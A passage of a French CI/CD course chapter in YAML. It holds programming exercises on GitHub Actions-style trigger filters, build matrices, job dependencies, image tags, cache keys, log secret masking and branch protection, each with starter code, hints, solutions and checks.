@@ -1,0 +1,1422 @@
+# Module 11, chapitre 4 : CI/CD
+# Conventions : voir modules/m01/c01/chapter.yaml (`check`, `_sortie_`, `_code_`, `explanations`).
+
+lessons:
+  - file: 01-objectifs.md
+  - file: 02-introduction.md
+  - file: 03-explications.md
+  - file: 04-videos.md
+  - file: 05-code-commente.md
+  - file: 06-demonstrations.md
+  - file: 07-exercices.md
+  - file: 08-quiz.md
+  - file: 09-tp.md
+  - file: 10-correction.md
+  - file: 11-projet.md
+  - file: 12-evaluation.md
+
+videos:
+  - title: Vidéo originale de l'Academy
+    source: placeholder
+    description: >-
+      Emplacement réservé à une vidéo pédagogique originale sur les workflows GitHub Actions, les barrières de qualité et la publication d'images.
+      Elle s'ajoute depuis l'espace administrateur.
+
+exercises:
+  # ------------------------------------------------------------------------------------------ 1
+  - key: ex01-declencheur
+    title: Les filtres de déclenchement
+    difficulty: facile
+    objective: Appliquer les filtres de branches et de chemins d'un workflow.
+    statement: |
+      Écrivez `declenche(regles, branche, fichiers)` : `regles` peut contenir `branches` (au moins une doit correspondre), `branches-ignore` (aucune ne doit correspondre), `paths` (au moins un fichier doit correspondre à un motif) et `paths-ignore` (le workflow se déclenche seulement si au moins un fichier ne correspond à **aucun** motif ignoré). Utilisez `fnmatch.fnmatch`. Une clé absente n'impose rien.
+    starter_code: |
+      import fnmatch
+
+
+      def declenche(regles, branche, fichiers):
+          return branche in regles.get("branches", [branche])
+
+
+      R = {"branches": ["main", "release/*"], "paths-ignore": ["docs/*", "*.md"]}
+      print(declenche(R, "main", ["app/api.py", "README.md"]), declenche(R, "main", ["docs/guide.md", "CHANGELOG.md"]), declenche(R, "dev", ["app/api.py"]))
+    hints:
+      - "Écrivez une petite fonction `correspond(nom, motifs)`."
+      - "Pour `paths-ignore` : `any(not correspond(f, motifs) for f in fichiers)`."
+      - "Testez chaque clé l'une après l'autre et renvoyez `False` dès qu'une règle échoue."
+    solution: |
+      import fnmatch
+
+
+      def declenche(regles, branche, fichiers):
+          correspond = lambda nom, motifs: any(fnmatch.fnmatch(nom, m) for m in motifs)
+          if "branches" in regles and not correspond(branche, regles["branches"]):
+              return False
+          if "branches-ignore" in regles and correspond(branche, regles["branches-ignore"]):
+              return False
+          if "paths" in regles and not any(correspond(f, regles["paths"]) for f in fichiers):
+              return False
+          if "paths-ignore" in regles and not any(not correspond(f, regles["paths-ignore"]) for f in fichiers):
+              return False
+          return True
+
+
+      R = {"branches": ["main", "release/*"], "paths-ignore": ["docs/*", "*.md"]}
+      print(declenche(R, "main", ["app/api.py", "README.md"]), declenche(R, "main", ["docs/guide.md", "CHANGELOG.md"]), declenche(R, "dev", ["app/api.py"]))
+    explanations:
+      1: "La correspondance de motifs."
+      4: "La fonction reçoit les règles, la branche et les fichiers modifiés."
+      5: "Un nom correspond-il à l'un des motifs ?"
+      6: "Branche hors de la liste."
+      7: "Pas de déclenchement."
+      8: "Branche ignorée."
+      9: "Pas de déclenchement."
+      10: "Aucun fichier dans les chemins surveillés."
+      11: "Pas de déclenchement."
+      12: "Tous les fichiers sont dans les chemins ignorés."
+      13: "Pas de déclenchement."
+      14: "Toutes les règles sont satisfaites."
+      17: "Main et release, sauf la documentation."
+      18: "Affiche True False False."
+    check: |
+      assert declenche(R, "main", ["app/api.py", "README.md"]) and not declenche(R, "main", ["docs/guide.md", "CHANGELOG.md"])
+      assert not declenche(R, "dev", ["app/api.py"]) and declenche(R, "release/2.0", ["app/x.py"])
+      assert declenche({}, "dev", []) and not declenche({"branches-ignore": ["wip/*"]}, "wip/essai", ["a.py"])
+      assert declenche({"paths": ["app/**"]}, "x", ["app/a/b.py"]) and not declenche({"paths": ["app/**"]}, "x", ["tests/t.py"])
+
+  # ------------------------------------------------------------------------------------------ 2
+  - key: ex02-matrice
+    title: Développer une matrice
+    difficulty: facile
+    objective: Calculer les combinaisons d'une matrice avec include et exclude.
+    statement: |
+      Écrivez `developper(matrice)` qui renvoie la liste des combinaisons : le produit cartésien des listes (dans l'ordre des clés, la dernière clé variant le plus vite), sans les combinaisons qui contiennent **toutes** les paires d'une entrée de `exclude` (une exclusion peut ne préciser qu'une partie des clés), puis les entrées de `include`, ajoutées à la fin si elles ne sont pas déjà présentes.
+    starter_code: |
+      import itertools
+
+
+      def developper(matrice):
+          return []
+
+
+      M = {"python": ["3.11", "3.12"], "os": ["ubuntu", "windows", "macos"],
+           "exclude": [{"os": "macos"}, {"python": "3.11", "os": "windows"}],
+           "include": [{"python": "3.13", "os": "ubuntu"}, {"python": "3.12", "os": "ubuntu"}]}
+      for c in developper(M):
+          print(c)
+    hints:
+      - "`itertools.product(*listes)` fait varier la dernière liste le plus vite."
+      - "Une combinaison est exclue si `all(c.get(k) == v for k, v in e.items())` pour une entrée `e`."
+      - "Ajoutez une entrée d'`include` seulement si elle n'est pas déjà dans la liste."
+    solution: |
+      import itertools
+
+
+      def developper(matrice):
+          cles = [k for k in matrice if k not in ("include", "exclude")]
+          combinaisons = [dict(zip(cles, valeurs)) for valeurs in itertools.product(*(matrice[k] for k in cles))]
+          exclue = lambda c: any(all(c.get(k) == v for k, v in e.items()) for e in matrice.get("exclude", []))
+          resultat = [c for c in combinaisons if not exclue(c)]
+          for entree in matrice.get("include", []):
+              if entree not in resultat:
+                  resultat.append(dict(entree))
+          return resultat
+
+
+      M = {"python": ["3.11", "3.12"], "os": ["ubuntu", "windows", "macos"],
+           "exclude": [{"os": "macos"}, {"python": "3.11", "os": "windows"}],
+           "include": [{"python": "3.13", "os": "ubuntu"}, {"python": "3.12", "os": "ubuntu"}]}
+      for c in developper(M):
+          print(c)
+    explanations:
+      1: "Le produit cartésien."
+      4: "La fonction reçoit la matrice."
+      5: "Les clés qui portent des listes."
+      6: "Toutes les combinaisons."
+      7: "Une combinaison est exclue si elle contient toutes les paires d'une exclusion."
+      8: "Les combinaisons gardées."
+      9: "Les ajouts."
+      10: "Absent de la liste."
+      11: "Ajouté à la fin."
+      12: "Les combinaisons."
+      15: "Deux versions, trois systèmes."
+      16: "macOS exclu, et 3.11 sous Windows."
+      17: "Un ajout nouveau et un ajout déjà présent."
+      18: "Pour chaque combinaison."
+      19: "Affiche quatre combinaisons."
+    check: |
+      assert developper(M) == [{"python": "3.11", "os": "ubuntu"}, {"python": "3.12", "os": "ubuntu"}, {"python": "3.12", "os": "windows"}, {"python": "3.13", "os": "ubuntu"}]
+      assert developper({"a": [1, 2], "b": ["x", "y"]}) == [{"a": 1, "b": "x"}, {"a": 1, "b": "y"}, {"a": 2, "b": "x"}, {"a": 2, "b": "y"}]
+      assert developper({"a": [1, 2], "exclude": [{"a": 2}], "include": [{"a": 3}]}) == [{"a": 1}, {"a": 3}]
+
+  # ------------------------------------------------------------------------------------------ 3
+  - key: ex03-vagues
+    title: Les vagues de jobs
+    difficulty: facile
+    objective: Ordonner des jobs selon needs et estimer la durée d'un pipeline.
+    statement: |
+      `jobs` associe un nom à `{"needs": [...], "duree": minutes}`. Écrivez `vagues(jobs)` qui renvoie la liste des vagues : la première contient les jobs sans dépendance, chaque vague suivante les jobs dont toutes les dépendances sont dans les vagues précédentes (noms triés dans chaque vague). Levez `ValueError("dépendance inconnue : <job> → <dep>")` ou `ValueError("cycle")`. Écrivez `duree_totale(jobs)` : les jobs d'une vague tournent en parallèle, la durée est la somme, sur les vagues, de la plus longue durée de la vague.
+    starter_code: |
+      def vagues(jobs):
+          return [sorted(jobs)]
+
+
+      def duree_totale(jobs):
+          return sum(j["duree"] for j in jobs.values())
+
+
+      J = {"lint": {"needs": [], "duree": 1}, "types": {"needs": [], "duree": 2}, "tests": {"needs": ["lint"], "duree": 6},
+           "donnees": {"needs": ["lint"], "duree": 4}, "image": {"needs": ["tests", "donnees", "types"], "duree": 5}}
+      print(vagues(J), duree_totale(J))
+    hints:
+      - "Vérifiez d'abord que toutes les dépendances existent."
+      - "À chaque tour, les jobs prêts sont ceux dont les dépendances sont toutes placées."
+      - "Si aucun job n'est prêt alors qu'il en reste, il y a un cycle."
+    solution: |
+      def vagues(jobs):
+          for nom, job in jobs.items():
+              for dep in job["needs"]:
+                  if dep not in jobs:
+                      raise ValueError(f"dépendance inconnue : {nom} → {dep}")
+          resultat, places = [], set()
+          while len(places) < len(jobs):
+              prets = sorted(n for n in jobs if n not in places and all(d in places for d in jobs[n]["needs"]))
+              if not prets:
+                  raise ValueError("cycle")
+              resultat.append(prets)
+              places |= set(prets)
+          return resultat
+
+
+      def duree_totale(jobs):
+          return sum(max(jobs[n]["duree"] for n in vague) for vague in vagues(jobs))
+
+
+      J = {"lint": {"needs": [], "duree": 1}, "types": {"needs": [], "duree": 2}, "tests": {"needs": ["lint"], "duree": 6},
+           "donnees": {"needs": ["lint"], "duree": 4}, "image": {"needs": ["tests", "donnees", "types"], "duree": 5}}
+      print(vagues(J), duree_totale(J))
+    explanations:
+      1: "La fonction reçoit les jobs."
+      2: "Chaque job."
+      3: "Chacune de ses dépendances."
+      4: "Inexistante."
+      5: "Erreur explicite."
+      6: "Les vagues et les jobs déjà placés."
+      7: "Tant qu'il reste des jobs."
+      8: "Les jobs dont toutes les dépendances sont placées."
+      9: "Aucun - les jobs restants s'attendent mutuellement."
+      10: "Erreur."
+      11: "Une nouvelle vague."
+      12: "Ses jobs sont placés."
+      13: "Les vagues."
+      16: "La durée du pipeline."
+      17: "La plus longue de chaque vague, additionnées."
+      20: "Cinq jobs."
+      21: "Suite des jobs."
+      22: "Affiche [['lint', 'types'], ['donnees', 'tests'], ['image']] 13."
+    check: |
+      assert vagues(J) == [["lint", "types"], ["donnees", "tests"], ["image"]] and duree_totale(J) == 13
+      for jobs, msg in [({"a": {"needs": ["b"], "duree": 1}, "b": {"needs": ["a"], "duree": 1}}, "cycle"), ({"a": {"needs": ["z"], "duree": 1}}, "dépendance inconnue : a → z")]:
+          try:
+              vagues(jobs); assert False
+          except ValueError as e:
+              assert str(e) == msg
+      assert vagues({}) == [] and duree_totale({"x": {"needs": [], "duree": 3}}) == 3
+
+  # ------------------------------------------------------------------------------------------ 4
+  - key: ex04-statuts
+    title: Propager les statuts
+    difficulty: intermediaire
+    objective: Reproduire la propagation des échecs entre jobs.
+    statement: |
+      `jobs` associe un nom à `{"needs": [...], "if": None | "always()" | "failure()", "continue_on_error": bool}` ; `resultats_bruts` donne le résultat qu'aurait un job s'il s'exécutait (`"succès"` ou `"échec"`). En parcourant les jobs dans l'ordre des vagues (fourni : `ordre`), écrivez `statuts(jobs, ordre, resultats_bruts)` : sans condition, un job est `"ignoré"` si une dépendance n'est pas en `"succès"` ; avec `if: "always()"`, il s'exécute toujours ; avec `if: "failure()"`, il s'exécute seulement si au moins une dépendance est en `"échec"` (sinon `"ignoré"`). Un job exécuté prend son résultat brut, sauf qu'un `"échec"` avec `continue_on_error` devient `"succès"`. Renvoyez aussi la conclusion du workflow : `"échec"` si un job est en échec, sinon `"succès"`.
+    starter_code: |
+      def statuts(jobs, ordre, resultats_bruts):
+          return dict(resultats_bruts), "succès"
+
+
+      JOBS = {"tests": {"needs": [], "if": None, "continue_on_error": False},
+              "audit": {"needs": [], "if": None, "continue_on_error": True},
+              "image": {"needs": ["tests", "audit"], "if": None, "continue_on_error": False},
+              "deployer": {"needs": ["image"], "if": None, "continue_on_error": False},
+              "alerter": {"needs": ["tests", "image"], "if": "failure()", "continue_on_error": False},
+              "nettoyer": {"needs": ["deployer"], "if": "always()", "continue_on_error": False}}
+      ORDRE = ["audit", "tests", "image", "alerter", "deployer", "nettoyer"]
+      print(statuts(JOBS, ORDRE, {"tests": "échec", "audit": "échec", "image": "succès", "deployer": "succès", "alerter": "succès", "nettoyer": "succès"}))
+    hints:
+      - "Calculez d'abord les statuts des dépendances : `[etat[d] for d in job[\"needs\"]]`."
+      - "Trois cas selon `job[\"if\"]`."
+      - "La conclusion regarde les statuts finaux, après `continue_on_error`."
+    solution: |
+      def statuts(jobs, ordre, resultats_bruts):
+          etat = {}
+          for nom in ordre:
+              job = jobs[nom]
+              deps = [etat[d] for d in job["needs"]]
+              if job["if"] == "always()":
+                  execute = True
+              elif job["if"] == "failure()":
+                  execute = "échec" in deps
+              else:
+                  execute = all(d == "succès" for d in deps)
+              if not execute:
+                  etat[nom] = "ignoré"
+              elif resultats_bruts[nom] == "échec" and job["continue_on_error"]:
+                  etat[nom] = "succès"
+              else:
+                  etat[nom] = resultats_bruts[nom]
+          conclusion = "échec" if "échec" in etat.values() else "succès"
+          return etat, conclusion
+
+
+      JOBS = {"tests": {"needs": [], "if": None, "continue_on_error": False},
+              "audit": {"needs": [], "if": None, "continue_on_error": True},
+              "image": {"needs": ["tests", "audit"], "if": None, "continue_on_error": False},
+              "deployer": {"needs": ["image"], "if": None, "continue_on_error": False},
+              "alerter": {"needs": ["tests", "image"], "if": "failure()", "continue_on_error": False},
+              "nettoyer": {"needs": ["deployer"], "if": "always()", "continue_on_error": False}}
+      ORDRE = ["audit", "tests", "image", "alerter", "deployer", "nettoyer"]
+      print(statuts(JOBS, ORDRE, {"tests": "échec", "audit": "échec", "image": "succès", "deployer": "succès", "alerter": "succès", "nettoyer": "succès"}))
+    explanations:
+      1: "La fonction reçoit les jobs, leur ordre et leurs résultats bruts."
+      2: "Les statuts finaux."
+      3: "Dans l'ordre des vagues."
+      4: "Le job."
+      5: "Les statuts de ses dépendances."
+      6: "Toujours exécuté."
+      7: "Oui."
+      8: "Exécuté en cas d'échec."
+      9: "Si une dépendance a échoué."
+      10: "Sans condition."
+      11: "Si toutes les dépendances ont réussi."
+      12: "Non exécuté."
+      13: "Ignoré."
+      14: "Échec toléré."
+      15: "Compte comme un succès."
+      16: "Sinon."
+      17: "Son résultat brut."
+      18: "La conclusion du workflow."
+      19: "Les statuts et la conclusion."
+      22: "Six jobs, dont un audit toléré, une alerte et un nettoyage."
+      23: "Suite des jobs."
+      24: "Suite des jobs."
+      25: "Suite des jobs."
+      26: "Suite des jobs."
+      27: "Suite des jobs."
+      28: "L'ordre des vagues."
+      29: "Les tests échouent - l'image et le déploiement sont ignorés, l'alerte et le nettoyage tournent."
+    check: |
+      e, c = statuts(JOBS, ORDRE, {"tests": "échec", "audit": "échec", "image": "succès", "deployer": "succès", "alerter": "succès", "nettoyer": "succès"})
+      assert e == {"audit": "succès", "tests": "échec", "image": "ignoré", "alerter": "succès", "deployer": "ignoré", "nettoyer": "succès"} and c == "échec"
+      tout_ok = {n: "succès" for n in JOBS}
+      e2, c2 = statuts(JOBS, ORDRE, tout_ok)
+      assert e2["alerter"] == "ignoré" and e2["deployer"] == "succès" and c2 == "succès"
+      e3, _ = statuts(JOBS, ORDRE, dict(tout_ok, image="échec"))
+      assert e3["alerter"] == "succès" and e3["deployer"] == "ignoré" and e3["nettoyer"] == "succès"
+
+  # ------------------------------------------------------------------------------------------ 5
+  - key: ex05-etiquettes
+    title: Les étiquettes d'une image
+    difficulty: intermediaire
+    objective: Dériver les étiquettes d'image d'une référence Git.
+    statement: |
+      Écrivez `etiquettes(ref, sha, derniere_version)` : `ref` vaut `refs/heads/<branche>` ou `refs/tags/<tag>`. Toujours `sha-<7 premiers caractères>`. Pour une branche : son nom, où les `/` deviennent des `-` (`feature/x` → `feature-x`). Pour une étiquette `vX.Y.Z` : `X.Y.Z`, `X.Y`, `X`, et `latest` seulement si cette version est supérieure ou égale à `derniere_version` (une chaîne `"X.Y.Z"`, comparée numériquement) ; pour une pré-version `vX.Y.Z-suffixe` : seulement `X.Y.Z-suffixe` (jamais `latest` ni `X.Y`). Une autre étiquette ne produit que l'étiquette du commit.
+    starter_code: |
+      import re
+
+
+      def etiquettes(ref, sha, derniere_version):
+          return ["latest"]
+
+
+      print(etiquettes("refs/tags/v1.4.2", "c03d9b1e5f", "1.3.9"))
+      print(etiquettes("refs/tags/v1.2.7", "aa11bb22cc", "1.4.2"), etiquettes("refs/tags/v2.0.0-rc.1", "dd33ee44ff", "1.4.2"))
+      print(etiquettes("refs/heads/feature/rag", "0123456789", "1.4.2"))
+    hints:
+      - "`re.fullmatch(r\"v(\\d+)\\.(\\d+)\\.(\\d+)(-[\\w.]+)?\", tag)`."
+      - "Comparez des tuples d'entiers : `(1, 10, 0) > (1, 9, 3)`."
+      - "`ref.removeprefix(\"refs/heads/\")`."
+    solution: |
+      import re
+
+
+      def etiquettes(ref, sha, derniere_version):
+          tags = [f"sha-{sha[:7]}"]
+          if ref.startswith("refs/heads/"):
+              return tags + [ref.removeprefix("refs/heads/").replace("/", "-")]
+          m = re.fullmatch(r"v(\d+)\.(\d+)\.(\d+)(-[\w.]+)?", ref.removeprefix("refs/tags/"))
+          if not m:
+              return tags
+          majeur, mineur, correctif, suffixe = m.groups()
+          if suffixe:
+              return tags + [f"{majeur}.{mineur}.{correctif}{suffixe}"]
+          tags += [f"{majeur}.{mineur}.{correctif}", f"{majeur}.{mineur}", majeur]
+          if (int(majeur), int(mineur), int(correctif)) >= tuple(int(x) for x in derniere_version.split(".")):
+              tags.append("latest")
+          return tags
+
+
+      print(etiquettes("refs/tags/v1.4.2", "c03d9b1e5f", "1.3.9"))
+      print(etiquettes("refs/tags/v1.2.7", "aa11bb22cc", "1.4.2"), etiquettes("refs/tags/v2.0.0-rc.1", "dd33ee44ff", "1.4.2"))
+      print(etiquettes("refs/heads/feature/rag", "0123456789", "1.4.2"))
+    explanations:
+      1: "Les expressions régulières."
+      4: "La fonction reçoit la référence, le commit et la dernière version publiée."
+      5: "L'étiquette du commit, toujours."
+      6: "Une branche."
+      7: "Son nom, sans barre oblique."
+      8: "Une étiquette au format sémantique, avec un suffixe facultatif."
+      9: "Autre format."
+      10: "Seulement le commit."
+      11: "Les composantes."
+      12: "Une pré-version."
+      13: "Son numéro complet, rien d'autre."
+      14: "Version, mineure et majeure."
+      15: "Pas plus ancienne que la dernière version publiée."
+      16: "Elle devient latest."
+      17: "Les étiquettes."
+      20: "Une nouvelle version."
+      21: "Un correctif d'une ancienne branche, et une pré-version."
+      22: "Une branche de fonctionnalité."
+    check: |
+      assert etiquettes("refs/tags/v1.4.2", "c03d9b1e5f", "1.3.9") == ["sha-c03d9b1", "1.4.2", "1.4", "1", "latest"]
+      assert etiquettes("refs/tags/v1.2.7", "aa11bb22cc", "1.4.2") == ["sha-aa11bb2", "1.2.7", "1.2", "1"]
+      assert etiquettes("refs/tags/v2.0.0-rc.1", "dd33ee44ff", "1.4.2") == ["sha-dd33ee4", "2.0.0-rc.1"]
+      assert etiquettes("refs/heads/feature/rag", "0123456789", "1.4.2") == ["sha-0123456", "feature-rag"]
+      assert etiquettes("refs/tags/essai", "0123456789", "1.0.0") == ["sha-0123456"] and etiquettes("refs/tags/v1.10.0", "0123456789", "1.9.3")[-1] == "latest"
+
+  # ------------------------------------------------------------------------------------------ 6
+  - key: ex06-cache
+    title: Clés de cache et restore-keys
+    difficulty: intermediaire
+    objective: Reproduire la recherche de cache de GitHub Actions.
+    statement: |
+      Écrivez `cle(prefixe, fichiers)` qui renvoie `prefixe + "-" + 8 premiers caractères du sha256` du contenu concaténé des fichiers triés par nom. Écrivez `restaurer(caches, cle_exacte, restore_keys)` : `caches` est une liste de `(cle, date)` (date entière). Renvoyez `("exact", cle)` si la clé exacte existe ; sinon, pour chaque préfixe de `restore_keys` dans l'ordre, la clé **la plus récente** qui commence par ce préfixe, avec `("partiel", cle)` ; sinon `("absent", None)`.
+    starter_code: |
+      import hashlib
+
+
+      def cle(prefixe, fichiers):
+          return prefixe
+
+
+      def restaurer(caches, cle_exacte, restore_keys):
+          return ("absent", None)
+
+
+      F = {"requirements.txt": "pandas==2.2\n", "requirements-dev.txt": "pytest==8.3\n"}
+      k = cle("pip-linux-3.12", F)
+      CACHES = [("pip-linux-3.12-0a1b2c3d", 10), ("pip-linux-3.12-9f8e7d6c", 14), ("pip-linux-3.11-11112222", 20), (k, 3)]
+      print(k, restaurer(CACHES, k, []), restaurer(CACHES, "pip-linux-3.12-nouveau0", ["pip-linux-3.12-", "pip-linux-"]))
+    hints:
+      - "`hashlib.sha256(texte.encode()).hexdigest()[:8]`."
+      - "`max(candidats, key=lambda c: c[1])` donne le plus récent."
+      - "Parcourez les préfixes dans l'ordre et arrêtez-vous au premier qui trouve."
+    solution: |
+      import hashlib
+
+
+      def cle(prefixe, fichiers):
+          contenu = "".join(fichiers[nom] for nom in sorted(fichiers))
+          return prefixe + "-" + hashlib.sha256(contenu.encode()).hexdigest()[:8]
+
+
+      def restaurer(caches, cle_exacte, restore_keys):
+          if any(c == cle_exacte for c, _ in caches):
+              return ("exact", cle_exacte)
+          for prefixe in restore_keys:
+              candidats = [(c, d) for c, d in caches if c.startswith(prefixe)]
+              if candidats:
+                  return ("partiel", max(candidats, key=lambda c: c[1])[0])
+          return ("absent", None)
+
+
+      F = {"requirements.txt": "pandas==2.2\n", "requirements-dev.txt": "pytest==8.3\n"}
+      k = cle("pip-linux-3.12", F)
+      CACHES = [("pip-linux-3.12-0a1b2c3d", 10), ("pip-linux-3.12-9f8e7d6c", 14), ("pip-linux-3.11-11112222", 20), (k, 3)]
+      print(k, restaurer(CACHES, k, []), restaurer(CACHES, "pip-linux-3.12-nouveau0", ["pip-linux-3.12-", "pip-linux-"]))
+    explanations:
+      1: "Le hachage."
+      4: "La clé de cache."
+      5: "Le contenu des fichiers, dans un ordre stable."
+      6: "Le préfixe suivi d'une empreinte courte."
+      9: "La recherche d'un cache."
+      10: "La clé exacte existe."
+      11: "Restauration complète."
+      12: "Chaque préfixe de repli, dans l'ordre."
+      13: "Les caches qui commencent par ce préfixe."
+      14: "Au moins un."
+      15: "Le plus récent."
+      16: "Rien ne convient."
+      19: "Deux fichiers de dépendances."
+      20: "La clé calculée."
+      21: "Quatre caches existants."
+      22: "Affiche la clé, une restauration exacte et une restauration partielle du cache 3.12 le plus récent."
+    check: |
+      import hashlib as _h
+      assert k == "pip-linux-3.12-" + _h.sha256("pytest==8.3\npandas==2.2\n".encode()).hexdigest()[:8]
+      assert restaurer(CACHES, k, []) == ("exact", k)
+      assert restaurer(CACHES, "pip-linux-3.12-nouveau0", ["pip-linux-3.12-", "pip-linux-"]) == ("partiel", "pip-linux-3.12-9f8e7d6c")
+      assert restaurer(CACHES, "x", ["pip-linux-3.13-", "pip-linux-"]) == ("partiel", "pip-linux-3.11-11112222")
+      assert restaurer(CACHES, "x", ["npm-"]) == ("absent", None) and restaurer([], "x", ["p"]) == ("absent", None)
+
+  # ------------------------------------------------------------------------------------------ 7
+  - key: ex07-masquage
+    title: Masquer les secrets dans les journaux
+    difficulty: avance
+    objective: Masquer des secrets et détecter leurs variantes encodées.
+    statement: |
+      Écrivez `masquer(journal, secrets)` : `journal` est une liste de lignes. Chaque secret (et, pour un secret sur plusieurs lignes, **chacune de ses lignes** non vides) est remplacé par `***`. Les valeurs de moins de 4 caractères ne sont pas masquées (trop de faux positifs). Les valeurs plus longues sont remplacées d'abord, pour qu'une valeur incluse dans une autre ne laisse pas de fragment. Écrivez aussi `fuites(journal, secrets)` qui renvoie la liste triée des numéros de ligne (à partir de 1) contenant une variante non masquée d'un secret d'au moins 4 caractères : son encodage base64, son inverse, ou sa version en majuscules si elle diffère.
+    starter_code: |
+      import base64
+
+
+      def masquer(journal, secrets):
+          return journal
+
+
+      def fuites(journal, secrets):
+          return []
+
+
+      SECRETS = {"TOKEN": "ghp_8f3k2LmQ9x", "CLE": "-----BEGIN KEY-----\nMIIBabc123\n-----END KEY-----", "ID": "42"}
+      J = ["connexion avec ghp_8f3k2LmQ9x", "clé : MIIBabc123", "utilisateur 42", "jeton encodé : " + base64.b64encode(b"ghp_8f3k2LmQ9x").decode(),
+           "jeton inversé : x9QmL2k3f8_phg", "ok"]
+      print(masquer(J, SECRETS))
+      print(fuites(J, SECRETS))
+    hints:
+      - "Construisez la liste des valeurs à masquer, puis triez-la par longueur décroissante."
+      - "`valeur.splitlines()` pour les secrets sur plusieurs lignes."
+      - "`base64.b64encode(valeur.encode()).decode()` et `valeur[::-1]`."
+    solution: |
+      import base64
+
+
+      def masquer(journal, secrets):
+          valeurs = set()
+          for secret in secrets.values():
+              for v in [secret] + secret.splitlines():
+                  if len(v.strip()) >= 4:
+                      valeurs.add(v)
+          resultat = []
+          for ligne in journal:
+              for v in sorted(valeurs, key=len, reverse=True):
+                  ligne = ligne.replace(v, "***")
+              resultat.append(ligne)
+          return resultat
+
+
+      def fuites(journal, secrets):
+          variantes = set()
+          for secret in secrets.values():
+              if len(secret) >= 4:
+                  variantes |= {base64.b64encode(secret.encode()).decode(), secret[::-1]}
+                  if secret.upper() != secret:
+                      variantes.add(secret.upper())
+          return sorted(i for i, ligne in enumerate(journal, start=1) if any(v in ligne for v in variantes))
+
+
+      SECRETS = {"TOKEN": "ghp_8f3k2LmQ9x", "CLE": "-----BEGIN KEY-----\nMIIBabc123\n-----END KEY-----", "ID": "42"}
+      J = ["connexion avec ghp_8f3k2LmQ9x", "clé : MIIBabc123", "utilisateur 42", "jeton encodé : " + base64.b64encode(b"ghp_8f3k2LmQ9x").decode(),
+           "jeton inversé : x9QmL2k3f8_phg", "ok"]
+      print(masquer(J, SECRETS))
+      print(fuites(J, SECRETS))
+    explanations:
+      1: "L'encodage base64."
+      4: "Masquer les secrets d'un journal."
+      5: "Les valeurs à masquer."
+      6: "Chaque secret."
+      7: "Le secret entier et chacune de ses lignes."
+      8: "Assez long pour être masqué."
+      9: "Retenu."
+      10: "Le journal masqué."
+      11: "Chaque ligne."
+      12: "Les valeurs les plus longues d'abord."
+      13: "Remplacée."
+      14: "Ligne masquée."
+      15: "Le journal."
+      18: "Détecter les variantes non masquées."
+      19: "Les variantes."
+      20: "Chaque secret."
+      21: "Assez long."
+      22: "Encodé en base64 et inversé."
+      23: "En majuscules, si cela change quelque chose."
+      24: "Ajouté."
+      25: "Les lignes qui contiennent une variante."
+      28: "Trois secrets, dont une clé sur plusieurs lignes et une valeur trop courte."
+      29: "Six lignes de journal."
+      30: "Suite du journal."
+      31: "Affiche le journal masqué - le jeton et la ligne de la clé, mais pas 42."
+      32: "Affiche [4, 5] - les variantes encodée et inversée."
+    check: |
+      m = masquer(J, SECRETS)
+      assert m[:3] == ["connexion avec ***", "clé : ***", "utilisateur 42"] and m[5] == "ok"
+      assert fuites(J, SECRETS) == [4, 5] and fuites(m, SECRETS) == [4, 5]
+      assert masquer(["abcdef abcd"], {"a": "abcd", "b": "abcdef"}) == ["*** ***"]
+      assert fuites(["GHP_8F3K2LMQ9X"], SECRETS) == [1] and fuites(["rien"], {}) == []
+
+  # ------------------------------------------------------------------------------------------ 8
+  - key: ex08-protection
+    title: La protection de branche
+    difficulty: avance
+    objective: Décider si une pull request peut être fusionnée.
+    statement: |
+      Écrivez `peut_fusionner(pr, regles)` qui renvoie `(bool, raisons)`. `pr` contient `"commits"` (liste ordonnée de SHA, le dernier est la tête), `"controles"` (liste de `(sha, nom, statut)`, plusieurs exécutions possibles pour un même contrôle : la **dernière** de la liste fait foi), `"relectures"` (liste de `(auteur, sha, etat)` avec `etat` `"approuvé"` ou `"changements demandés"`), `"auteur"`. `regles` contient `"controles_requis"`, `"approbations"` (nombre minimal), `"invalider_anciennes"` (si vrai, seules comptent les relectures faites sur la tête). Raisons, dans cet ordre : `"contrôle <nom> manquant"` ou `"contrôle <nom> en <statut>"` pour chaque contrôle requis (ordre de la liste), en ne regardant que les exécutions sur la tête ; `"changements demandés par <auteur>"` (pour chaque relecteur dont la dernière relecture prise en compte demande des changements, auteurs triés) ; `"approbations : <n>/<requis>"` si insuffisant. L'auteur de la PR ne peut pas s'approuver, et un relecteur compte une seule fois (sa dernière relecture prise en compte).
+    starter_code: |
+      def peut_fusionner(pr, regles):
+          return True, []
+
+
+      PR = {"auteur": "lea", "commits": ["a1", "b2", "c3"],
+            "controles": [("b2", "tests", "succès"), ("c3", "tests", "échec"), ("c3", "tests", "succès"), ("c3", "qualite", "succès"), ("b2", "image", "succès")],
+            "relectures": [("sam", "b2", "approuvé"), ("lea", "c3", "approuvé"), ("noor", "c3", "changements demandés"), ("noor", "c3", "approuvé"), ("ines", "b2", "changements demandés")]}
+      REGLES = {"controles_requis": ["qualite", "tests", "image"], "approbations": 2, "invalider_anciennes": True}
+      print(peut_fusionner(PR, REGLES))
+      print(peut_fusionner(PR, dict(REGLES, invalider_anciennes=False, controles_requis=["qualite", "tests"])))
+    hints:
+      - "Un dictionnaire `{nom: statut}` rempli dans l'ordre garde la dernière exécution sur la tête."
+      - "De même, `{auteur: etat}` pour les relectures prises en compte, en excluant l'auteur de la PR."
+      - "Comptez les `\"approuvé\"` dans ce dictionnaire."
+    solution: |
+      def peut_fusionner(pr, regles):
+          tete, raisons = pr["commits"][-1], []
+          derniers = {}
+          for sha, nom, statut in pr["controles"]:
+              if sha == tete:
+                  derniers[nom] = statut
+          for nom in regles["controles_requis"]:
+              if nom not in derniers:
+                  raisons.append(f"contrôle {nom} manquant")
+              elif derniers[nom] != "succès":
+                  raisons.append(f"contrôle {nom} en {derniers[nom]}")
+          avis = {}
+          for auteur, sha, etat in pr["relectures"]:
+              if auteur != pr["auteur"] and (sha == tete or not regles["invalider_anciennes"]):
+                  avis[auteur] = etat
+          raisons += [f"changements demandés par {a}" for a in sorted(avis) if avis[a] == "changements demandés"]
+          approbations = sum(1 for e in avis.values() if e == "approuvé")
+          if approbations < regles["approbations"]:
+              raisons.append(f"approbations : {approbations}/{regles['approbations']}")
+          return not raisons, raisons
+
+
+      PR = {"auteur": "lea", "commits": ["a1", "b2", "c3"],
+            "controles": [("b2", "tests", "succès"), ("c3", "tests", "échec"), ("c3", "tests", "succès"), ("c3", "qualite", "succès"), ("b2", "image", "succès")],
